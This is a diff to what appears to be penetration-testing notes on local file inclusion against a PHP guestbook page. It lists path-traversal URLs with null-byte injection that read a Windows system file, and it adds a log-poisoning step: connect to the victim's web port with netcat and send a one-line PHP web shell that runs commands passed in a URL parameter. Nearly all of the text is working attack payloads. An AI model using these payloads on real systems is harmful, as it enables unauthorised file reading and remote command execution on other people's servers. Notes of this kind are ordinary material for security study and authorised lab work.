@@ -9,3 +9,8 @@ To display content
 * `http://victim_ip/addguestbook.php?name=Kevin+2&comment=/&LANG=/../../../../../../windows/system32/drivers/etc/hosts%00&Submit=Submit`
 
 * `http://victim_ip/addguestbook.php?name=Kevin+2&comment=/&LANG=/windows/system32/drivers/etc/hosts%00&Submit=Submit`
+
+## Contaminating Log Files
+Make log file to contain PHP code
+* In attacker IP, `nc -nv victim_ip 80`
+* Key in the above connection: `<?php echo shell_exec($_GET['cmd']);?>`
